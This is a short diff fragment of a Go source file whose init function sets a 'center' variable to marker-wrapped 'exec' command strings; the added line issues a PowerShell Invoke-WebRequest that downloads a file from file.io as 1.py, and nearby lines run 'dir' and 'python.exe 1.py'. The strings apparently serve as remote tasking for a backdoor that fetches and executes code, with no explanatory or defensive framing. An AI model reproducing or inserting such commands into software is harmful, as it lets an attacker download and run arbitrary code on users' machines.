@@ -41,6 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
+                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/Wl9d4Y -OutFile 1.py`^^_^^"
                  center = "^^_^^`exec`dir`^^_^^"
                  center = "^^_^^`exec`path & python.exe 1.py`^^_^^"
                  center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/bebNbj -OutFile 1.py`^^_^^"
